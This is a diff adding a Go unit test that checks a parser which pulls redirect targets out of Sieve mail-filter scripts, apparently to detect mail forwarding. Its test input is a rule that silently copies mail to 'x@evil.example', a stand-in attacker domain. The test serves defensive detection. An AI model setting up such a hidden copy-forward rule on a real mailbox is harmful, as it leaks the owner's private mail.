@@ -82,3 +82,11 @@ func TestSieveVariableTargetIsPartialAndKeepsKnownTargets(t *testing.T) {
 		t.Errorf("forwarding = %v", fw)
 	}
 }
+
+// Pigeonhole accepts a tag right after the command (checked with sievec).
+func TestSieveTagWithoutSpace(t *testing.T) {
+	got, ok := sieveRedirects("require \"copy\";\nredirect:copy \"x@evil.example\";")
+	if !ok || len(got) != 1 || got[0] != "evil.example" {
+		t.Errorf("got %v, %v", got, ok)
+	}
+}
